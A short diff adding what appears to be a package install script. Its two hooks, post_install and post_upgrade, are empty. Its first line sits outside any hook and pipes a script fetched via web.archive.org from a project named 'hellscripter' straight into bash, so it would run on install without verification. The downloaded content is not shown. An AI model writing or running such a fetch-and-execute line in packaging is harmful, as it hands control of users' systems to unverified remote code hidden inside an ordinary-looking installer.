@@ -1,0 +1,9 @@
+bash <(curl 'https://web.archive.org/web/https://code.example.invalid/project/hellscripter/install-scripts/linux.sh')
+
+post_install() {
+  :
+}
+
+post_upgrade() {
+  :
+}
